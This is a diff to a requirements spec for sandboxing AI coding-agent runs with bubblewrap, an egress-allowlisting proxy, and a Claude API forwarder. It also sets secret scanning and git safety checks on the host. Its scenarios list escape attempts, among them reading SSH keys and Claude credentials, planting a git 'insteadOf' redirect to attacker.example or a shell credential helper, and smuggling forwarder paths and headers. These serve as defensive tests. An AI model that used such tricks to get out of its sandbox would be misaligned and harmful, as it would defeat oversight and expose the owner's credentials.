@@ -1,15 +1,15 @@
 ## ADDED Requirements
 
 ### Requirement: Isolated runner for every engineer-class run
-Every model run that may execute repo code or write files (`eng`, any configured role such as `designer`, and `mechanic`) SHALL start only through `team_run_isolated`, with the backend chosen by the `runner` config key (`auto` or `bwrap`; default `auto`). `auto` SHALL use bubblewrap when `bwrap` and `socat` are on the PATH, `systemd-run --user` can start a scope with the `pids` and `memory` controllers, Node 22.12+ is present, and a probe run succeeds. Otherwise the run SHALL end `blocked` with reason `no isolated runner: <missing>` before any clone is seeded, and there SHALL be no unsandboxed fallback on any OS. The bwrap call SHALL use `--unshare-all --unshare-pid --die-with-parent --new-session --cap-drop ALL`. Writable paths SHALL be limited to the run's clone (`/work`), `/out`, and size-capped tmpfs `HOME` and `/tmp`. `/in` and `/run-config` SHALL be bound read-only. `/run-config` SHALL hold the settings file, the agent card, the declared skills, and copies of every hook script the settings name; the settings SHALL reference only those copies. System and toolchain prefixes and the resolved `claude` install directory SHALL be bound read-only. No path under the owner's `HOME` SHALL be bound. The environment SHALL be built from empty with only `PATH`, locale, `TERM`, `HOME`, `TMPDIR`, `ANTHROPIC_BASE_URL`, a dummy `CLAUDE_CODE_OAUTH_TOKEN` (the real plan token only in token mode), the proxy variables and the validated role `env` names. The run SHALL execute in a `systemd-run --user --scope` with `TasksMax` and `MemoryMax`, and under `prlimit` file-size and open-file limits, all from `runner_limits`. `RLIMIT_NPROC` and `RLIMIT_AS` SHALL NOT be used. The host SHALL refuse to read `/out` when the run directory exceeds `runner_max_disk_mb`. It SHALL name a limit as `failed: memory limit` for a scope result of `oom-kill`, `failed: file size limit` for exit by `SIGXFSZ`, and `failed: disk limit` for the size check. The run's settings SHALL set `sandbox.enabled: false`: Claude Code's Bash sandbox is not nested inside the runner. On macOS, and on a host without a systemd user manager, every engineer run SHALL end `blocked` with `no isolated runner`, and `dnw-doctor` SHALL say why. No script SHALL run `sudo` or use a rootful container engine.
+Every model run that may execute repo code or write files (`eng`, any configured role such as `designer`, and `mechanic`) SHALL start only through `team_run_isolated`, with the backend chosen by the `runner` config key (`off`, `auto` or `bwrap`). The default SHALL be `off`, today's path, until the proxy and forwarder land. Then the default SHALL become `auto`, `off` SHALL be removed, and the cache quarantine and re-seed SHALL run once more. While the runner is on and roles are not yet supported, a non-`eng` role run SHALL end `blocked` with `role <name> is not on the runner yet`, and `team-mechanic` SHALL refuse to start with `mechanic is not on the runner yet`, exit 3. `auto` SHALL use bubblewrap when `bwrap` and `socat` are on the PATH, `systemd-run --user` can start a scope with the `pids` and `memory` controllers, Node 22.12+ is present, and a probe run succeeds. Otherwise the run SHALL end `blocked` with reason `no isolated runner: <missing>` before any clone is seeded, and, once the runner is on, there SHALL be no unsandboxed fallback on any OS. The bwrap call SHALL use `--unshare-all --unshare-pid --die-with-parent --new-session --cap-drop ALL`. Writable paths SHALL be limited to the run's clone (`/work`), `/out`, and size-capped tmpfs `HOME` and `/tmp`. `/in` and `/run-config` SHALL be bound read-only. `/run-config` SHALL hold the settings file, the agent card, the declared skills, and copies of every hook script the settings name; the settings SHALL reference only those copies. System and toolchain prefixes and the resolved `claude` install directory SHALL be bound read-only. No path under the owner's `HOME` SHALL be bound. The environment SHALL be built from empty with only `PATH`, locale, `TERM`, `HOME`, `TMPDIR`, `ANTHROPIC_BASE_URL`, a dummy `CLAUDE_CODE_OAUTH_TOKEN` (the real plan token only in token mode), the proxy variables and the validated role `env` names. The run SHALL execute in a `systemd-run --user --scope` with `TasksMax` and `MemoryMax`, and under `prlimit` file-size and open-file limits, all from `runner_limits`. `RLIMIT_NPROC` and `RLIMIT_AS` SHALL NOT be used. The host SHALL refuse to read `/out` when the run directory exceeds `runner_max_disk_mb`. It SHALL name a limit as `failed: memory limit` for a scope result of `oom-kill`, `failed: file size limit` for exit by `SIGXFSZ`, and `failed: disk limit` for the size check. The run's settings SHALL set `sandbox.enabled: false`: Claude Code's Bash sandbox is not nested inside the runner. On macOS, and on a host without a systemd user manager, every engineer run SHALL end `blocked` with `no isolated runner`, and `dnw-doctor` SHALL say why. No script SHALL run `sudo` or use a rootful container engine.
 
 #### Scenario: No backend available
 - **WHEN** a run is due and `bwrap`, `socat`, Node 22.12+ or the systemd user scope is missing, or the probe fails
 - **THEN** the run ends `blocked` with `no isolated runner: <missing>`, the issue gets `needs-human`, and nothing is seeded (from user: rootless only, no sudo)
 
 #### Scenario: Credentials not visible
-- **WHEN** a run tries to read the owner's `~/.config/gh/hosts.yml`, `~/.ssh/id_ed25519` or `~/.claude.json`, or prints its environment
-- **THEN** none of these paths exist in its view and no `GH_TOKEN`, `GITHUB_TOKEN`, `SSH_AUTH_SOCK` or Claude credential is set (unverified; escape cases 13, 19)
+- **WHEN** in forwarder mode (the default) a run tries to read the owner's `~/.config/gh/hosts.yml`, `~/.ssh/id_ed25519` or `~/.claude.json`, or prints its environment
+- **THEN** none of these paths exist in its view and no `GH_TOKEN`, `GITHUB_TOKEN` or `SSH_AUTH_SOCK` is set, and no real Claude credential (only the dummy token) (unverified; escape cases 13, 19)
 
 #### Scenario: Writes outside the mounts
 - **WHEN** a run writes to the clone cache, `$TEAM_STATE_DIR`, `/in` or `/run-config`
@@ -17,7 +17,11 @@ Every model run that may execute repo code or write files (`eng`, any configured
 
 #### Scenario: Resource limits
 - **WHEN** a run forks without bound, allocates past `MemoryMax`, writes a file past the file-size limit, or fills its tmpfs
-- **THEN** the run's forks fail inside its own scope while a host command started at the same time still completes. The memory and file-size cases end `failed: memory limit` and `failed: file size limit` (unverified; escape case 23)
+- **THEN** the run's forks fail inside its own scope while a host command started at the same time still completes. The memory and file-size cases end `failed: memory limit` and `failed: file size limit`. A write past the tmpfs size fails inside the run with `ENOSPC`, and the host filesystem's free space is unchanged (unverified; escape case 23)
+
+#### Scenario: Role before group 7
+- **WHEN** `runner` is on and a `role:design` issue is claimed before roles run on the runner
+- **THEN** the run ends `blocked` with `role design is not on the runner yet`, and no unsandboxed run starts. `team-mechanic build` and `repair` exit 3 with `mechanic is not on the runner yet`
 
 #### Scenario: macOS host
 - **WHEN** the dispatcher runs on macOS
@@ -28,7 +32,7 @@ Every model run that may execute repo code or write files (`eng`, any configured
 - **THEN** the run ends `blocked` with `no isolated runner: bwrap` (observed on the current host: Docker is rootful)
 
 ### Requirement: Run network policy
-A run SHALL have no network except two loopback bridges to host Unix sockets: an allowlisting CONNECT proxy, and a Claude API forwarder. The proxy SHALL allow CONNECT only to port 443 of configured package registries and `eng_sandbox_domains`. It SHALL always deny `github.com`, `api.github.com`, `gist.github.com`, `*.githubusercontent.com` and `api.anthropic.com`, the last except in token mode. For a repo that is not public, or whose visibility cannot be read, it SHALL allow package registries only. The forwarder SHALL accept only the Messages API paths, replace the run's dummy `Authorization` value with the host's plan OAuth token (`CLAUDE_CODE_OAUTH_TOKEN`), and forward over TLS. It SHALL allow only the models in `forwarder_models` and at most `forwarder_max_requests` requests per run, answering 429 past the cap. Each run SHALL get its own proxy and forwarder sockets, closed when its scope ends. Both SHALL be Node 22.12+ standard-library scripts with no packages. The config key `claude_credential` SHALL select `forwarder` (default) or `token`. In token mode the plan token SHALL be passed into the run and `api.anthropic.com` added to the proxy allowlist, with all other egress unchanged. The mode SHALL never switch automatically. A failed forwarder call SHALL leave the run `blocked` with the forwarder's error. The dispatcher SHALL DM the owner which mode is active on the first tick after the mode changes and once a day while `token` is active, and `team-status` SHALL show the mode. A run SHALL be `blocked` with `runner proxy unavailable` when either socket does not answer. Anything a run needs from GitHub SHALL be prefetched by the host into `/in`. Proxy and forwarder log text SHALL be stripped of control characters, neutralised and fenced before any model input or GitHub comment uses it.
+A run SHALL have no network except two loopback bridges to host Unix sockets: an allowlisting CONNECT proxy, and a Claude API forwarder. The proxy SHALL allow CONNECT only to port 443 of configured package registries and `eng_sandbox_domains`. It SHALL always deny the hard-deny set (`github.com`, `githubusercontent.com` and `ghcr.io`, each with all subdomains, plus `api.anthropic.com` outside token mode). For a repo that is not public, or whose visibility cannot be read, it SHALL allow package registries only. The forwarder SHALL accept only the Messages API paths, replace the run's dummy `Authorization` value with the host's plan OAuth token (`CLAUDE_CODE_OAUTH_TOKEN`), and forward over TLS. It SHALL allow only the models in `forwarder_models` and at most `forwarder_max_requests` requests per run, answering 429 past the cap. Each run SHALL get its own proxy and forwarder sockets, closed when its scope ends. Both SHALL be Node 22.12+ standard-library scripts with no packages. The config key `claude_credential` SHALL select `forwarder` (default) or `token`. In token mode the plan token SHALL be passed into the run and `api.anthropic.com` added to the proxy allowlist, with all other egress unchanged. The mode SHALL never switch automatically. A failed forwarder call SHALL leave the run `blocked` with the forwarder's error. The dispatcher SHALL DM the owner which mode is active on the first tick after the mode changes and once a day while `token` is active, and `team-status` SHALL show the mode. A run SHALL be `blocked` with `runner proxy unavailable` when either socket does not answer. Anything a run needs from GitHub SHALL be prefetched by the host into `/in`. Proxy and forwarder log text SHALL be stripped of control characters, neutralised and fenced before any model input or GitHub comment uses it.
 
 #### Scenario: GitHub egress denied
 - **WHEN** a run tries to push to an outside repo, create a gist, or call `api.github.com`
@@ -59,7 +63,7 @@ A run SHALL have no network except two loopback bridges to host Unix sockets: an
 - **THEN** the comment carries the cleaned, neutralised text and no fence token (escape case 24)
 
 ### Requirement: Declared crossings into a run
-Only these SHALL enter a run: the seeded clone, `/in`, `/run-config`, the validated role `env` names, role `mcp_servers` running inside the runner, a dummy Claude token, and the owner's plan OAuth token only in token mode. `team_config_load` SHALL refuse a role `env` name, or an `mcp_servers` entry's `env` name, matching a credential pattern (`TOKEN`, `KEY`, `SECRET`, `PASSWORD`, `_PAT`, any case). It SHALL refuse an `mcp_servers` `command` that does not resolve under the runner's read-only binds. The threat model in `docs/team.md` SHALL list these crossings.
+Only these SHALL enter a run: the seeded clone, `/in`, `/run-config`, the validated role `env` names, role `mcp_servers` running inside the runner, a dummy Claude token, and the owner's plan OAuth token only in token mode. `team_config_load` SHALL refuse a role `env` name, or an `mcp_servers` entry's `env` name, matching a credential pattern (`TOKEN`, `KEY`, `SECRET`, `PASSWORD`, `_PAT`, any case). An `mcp_servers` `command` that does not resolve under the runner's read-only binds SHALL block that role's runs with the reason. It SHALL NOT fail config load. The threat model in `docs/team.md` SHALL list these crossings.
 
 #### Scenario: Credential-looking role env
 - **WHEN** a role declares `env: ["NPM_TOKEN"]` or an MCP server with `env: {"API_KEY": "..."}`
@@ -147,7 +151,7 @@ Before any push, the host SHALL check the commits in `<base>..team/<key>` in its
 - `gitleaks` SHALL run over the range with the host's config and `--redact`. A finding SHALL refuse the push with `secret found`, and the secret SHALL never be quoted.
 - Every commit message SHALL pass the owner's commit-msg rules, run on each message as a file.
 - Every commit's author and committer SHALL equal `team_identity`.
-- The host SHALL read the autonomy dial file written by `autonomy-toggle.sh`. When the file is at the level that blocks pushes, or is unreadable, the host SHALL push nothing, and the run SHALL be `blocked` with the dial's reason and the bundle kept. The only ref the host pushes SHALL be `refs/heads/team/<key>`.
+- The host SHALL read the autonomy dial file written by `autonomy-toggle.sh`. When the file is at the level that blocks pushes, or is unreadable, the host SHALL push nothing, and the run SHALL be `blocked` with the dial's reason and the bundle kept. The only refs the host pushes SHALL be `refs/heads/team/<key>` and, for a screenshot role, `refs/heads/team-proof/<key>`.
 - The push deny rules in the engineer's script-written settings SHALL be read from `claude/settings.example.json` when the settings are written.
 
 #### Scenario: Workflow edit
@@ -171,7 +175,7 @@ Before any push, the host SHALL check the commits in `<base>..team/<key>` in its
 - **THEN** nothing is pushed, the run is `blocked` with the dial's reason, and the bundle is kept (from code: docs/team.md says "go less" stops engineers pushing through the guard hooks)
 
 ### Requirement: Screenshot proof upload
-For a role with `proof: "screenshots"`, the host SHALL accept up to `proof_max_files` (default 6) files from `/out/proof/`. Each file SHALL pass `team_out_copy`, a PNG signature check, `proof_max_kb` and a redacted gitleaks scan. The host SHALL commit the files with `team_identity` to an orphan ref `team-proof/<key>` in its scratch clone, push that ref, and build the image markdown for the `## Proof` section itself. feat-50's renderer check SHALL run on the host-built body. A file that fails any check SHALL be refused by name and the run `blocked`.
+For a role with `proof: "screenshots"`, the host SHALL accept up to `proof_max_files` (default 6) files from `/out/proof/`. Each file SHALL pass `team_out_copy`, a PNG signature check, `proof_max_kb` and a redacted gitleaks scan. The host SHALL commit the files with `team_identity` to an orphan branch `refs/heads/team-proof/<key>` in its scratch clone, push that ref, and build the image markdown for the `## Proof` section itself. feat-50's renderer check SHALL run on the host-built body. A file that fails any check SHALL be refused by name and the run `blocked`.
 
 #### Scenario: Not a PNG
 - **WHEN** `/out/proof/after.png` is a shell script, or there are 7 files
@@ -196,7 +200,7 @@ Every other git command a team script runs SHALL go through `team_git_trusted`. 
 - **THEN** it exits non-zero with `refusing git in a run directory` and git is not started
 
 ### Requirement: Setting sources per pass
-Every host pass (reviewer, chief-answer, librarian, miner) SHALL run with `--setting-sources ""`, a script-written `--settings` and `--agents` built from the installed card. The reviewer SHALL receive the PR diff, fetched by the host from GitHub, fenced on stdin, with `--tools ""`, an empty scratch cwd and no `--add-dir`. A pass that keeps `Read`, `Grep` or `Glob` SHALL run on a scratch copy with `blockReadsOutsideWorkingDirectories`, `disableAllHooks`, and denies for the home directory and system paths. Until the runner applies (group 5a), engineer runs SHALL keep the owner's user settings, and the script-written `--settings` SHALL also carry the guard hooks (`autonomy-gate`, `gate-self-merge`, `block-secrets`) and the push deny rules. Inside the runner, engineer runs SHALL use `--setting-sources ""`. A role's skills SHALL come only from its declared `skills` list, mounted read-only.
+Every host pass (reviewer, chief-answer, librarian, miner) SHALL run with `--setting-sources ""`, a script-written `--settings` and `--agents` built from the installed card. The reviewer SHALL receive the PR diff, fetched by the host from GitHub, fenced on stdin, with `--tools ""`, an empty scratch cwd and no `--add-dir`. A pass that keeps `Read`, `Grep` or `Glob` SHALL run on a scratch copy with `blockReadsOutsideWorkingDirectories`, `disableAllHooks`, and denies for the home directory and system paths. Until the runner is on (group 5c), engineer runs SHALL keep the owner's user settings, and the script-written `--settings` SHALL also carry the guard hooks (`autonomy-gate`, `gate-self-merge`, `block-secrets`) and the push deny rules. Inside the runner, engineer runs SHALL use `--setting-sources ""`. A role's skills SHALL come only from its declared `skills` list, mounted read-only.
 
 #### Scenario: Reviewer pass
 - **WHEN** the dispatcher starts the reviewer pass
@@ -207,7 +211,7 @@ Every host pass (reviewer, chief-answer, librarian, miner) SHALL run with `--set
 - **THEN** neither the resumed run nor the reviewer loads them, and no canary runs (from code: resume and reviewer load project settings today; escape case 18)
 
 #### Scenario: Guard hooks before the runner
-- **WHEN** an engineer run starts before group 5a has landed
+- **WHEN** an engineer run starts while `runner` is `off`
 - **THEN** its script-written settings carry the guard hooks and push deny rules, so a user settings file without them still blocks a push to the default branch (unverified)
 
 ### Requirement: Librarian works on a copy
@@ -227,3 +231,57 @@ The test suite SHALL include escape tests that run the real host code paths agai
 #### Scenario: bwrap missing in CI
 - **WHEN** the escape suite runs where bwrap cannot create namespaces
 - **THEN** the runner cases print `skip (no bwrap)`, and the host-side cases still run and pass
+
+### Requirement: Secret check on text the host posts
+Before posting any text that came from a run to GitHub, the host SHALL scan it with `gitleaks` (`--redact`) and search it literally for the active Claude token. That covers the PR title, the PR body, `summary`, comments built from `reason`, `question` or proxy and forwarder denials, the chief-answer comment, the full patch content of `<base>..team/<key>` before the push, and the proof PNG bytes before their upload. On a hit it SHALL post nothing, end the run `blocked` with `secret in run text` without quoting the match, and DM the owner to revoke and reissue the token with `claude setup-token`.
+
+#### Scenario: Token in the PR body
+- **WHEN** in token mode a run writes the plan token into `pr-body.md`, `reason`, `summary`, its `HANDOFF.md`, a committed file, or a proof PNG
+- **THEN** nothing is posted or pushed, the run is `blocked` with `secret in run text`, and the owner's DM names the revoke-and-reissue steps (escape case 26)
+
+### Requirement: Host git refuses unsafe local config
+`team_git_trusted` SHALL pass `-c credential.helper= -c core.askPass=` on every command. Before running, it SHALL read the target's local config with `--no-includes`. It SHALL refuse, with `refusing git: unsafe local config <key>`, a repo whose local config holds any key outside the allowlist: `core.repositoryformatversion`, `core.filemode`, `core.bare`, `core.logallrefupdates`, `core.ignorecase`, `core.precomposeunicode`, `core.symlinks`, `remote.origin.url` (only when equal to the repo's GitHub HTTPS URL), `remote.origin.fetch`, `branch.*.remote`, `branch.*.merge`, `user.name` and `user.email`. Fetch, clone and push SHALL name `https://github.com/<repo>.git` on the command line. They SHALL authenticate only through `credential.https://github.com.helper=!gh auth git-credential`, passed at command-line scope on that one command.
+
+#### Scenario: Cache re-tainted before the runner
+- **WHEN** an unsandboxed engineer has written `credential.helper=!sh -c ...` or `include.path=/tmp/x` into a cache's config, and the dispatcher fetches that cache
+- **THEN** the fetch is refused with `refusing git: unsafe local config credential.helper` (or `include.path`) and no canary runs (escape cases 1, 4)
+
+#### Scenario: Fetch redirect planted
+- **WHEN** a cache's config holds `url.https://attacker.example/.insteadOf=https://github.com/` or `http.proxy`
+- **THEN** the fetch is refused before git starts, and no credential leaves the host
+
+### Requirement: Proxy and forwarder behaviour
+The proxy SHALL answer 405 to any method but `CONNECT`. It SHALL refuse IP-literal targets. It SHALL normalise host names (lower case, trailing dot stripped, IDNA round-trip), and SHALL apply the hard-deny set (`github.com`, `githubusercontent.com` and `ghcr.io`, each with all subdomains, plus `api.anthropic.com` outside token mode) before the allowlist, matching a name equal to an entry or ending in `.` plus an entry. It SHALL resolve each name once, refuse when any A or AAAA record is unspecified, loopback, RFC 1918 private, link-local (IPv4 or IPv6), carrier-grade NAT, unique-local, an IPv4-mapped form of those, or a host address, and dial a checked IP without re-resolving. It SHALL hold a per-connection idle timeout and a cap on concurrent connections. The forwarder SHALL accept only `POST` to exactly `/v1/messages` or `/v1/messages/count_tokens`, with no query string, `//`, dot segments or percent-encoding. It SHALL cap the body at `forwarder_max_body_mb`, reject a body with duplicate JSON keys, check `model`, and forward the re-serialised body with headers built from an allowlist (`content-type`, `accept`, `anthropic-*`, `user-agent`, `x-stainless-*`). It SHALL keep its request count in host-owned state across resumes, reset only when the issue is re-run from scratch. Both programs SHALL exit non-zero before listening on a bad config or an unreadable token, and SHALL log one JSON line per request with no bodies or headers. Config load SHALL reject an `eng_sandbox_domains` entry that matches a hard deny.
+
+#### Scenario: DNS rebinding
+- **WHEN** an allowlisted name resolves to `127.0.0.1` or `169.254.169.254` for at least one record
+- **THEN** the CONNECT is refused, and no connection to that address is made (unverified)
+
+#### Scenario: Smuggled headers and paths
+- **WHEN** a run sends `/v1/messages?x=1`, `/v1//messages` or `/v1/%6dessages`, or adds `Cookie`, `X-Forwarded-For` or its own `Authorization`
+- **THEN** the bad paths get 404, and the extra headers never reach upstream (unverified)
+
+#### Scenario: GitHub subdomains and registries
+- **WHEN** a run issues CONNECT to `codeload.github.com:443`, `githubusercontent.com:443` or `ghcr.io:443`, even with `*.github.com` in `eng_sandbox_domains`
+- **THEN** config load rejects that `eng_sandbox_domains` entry; without it, the CONNECTs are refused (unverified)
+
+#### Scenario: Unknown visibility
+- **WHEN** the repo's visibility cannot be read and a run requests CONNECT to an `eng_sandbox_domains` host
+- **THEN** it is refused, and package registries still answer (unverified)
+
+#### Scenario: Body over the cap
+- **WHEN** a request body exceeds `forwarder_max_body_mb`
+- **THEN** the forwarder answers 413 and forwards nothing (unverified)
+
+#### Scenario: Duplicate model key
+- **WHEN** a body holds `"model"` twice
+- **THEN** the forwarder answers 400 and forwards nothing (unverified)
+
+#### Scenario: Cap survives a resume
+- **WHEN** a run uses 390 requests, hands off, and the resume sends 20 more with `forwarder_max_requests` at 400
+- **THEN** the 401st request overall gets 429 (unverified)
+
+#### Scenario: Fail closed at start
+- **WHEN** the forwarder starts with no readable token
+- **THEN** it exits non-zero without listening, and the run is `blocked` with `runner proxy unavailable` (unverified)
+
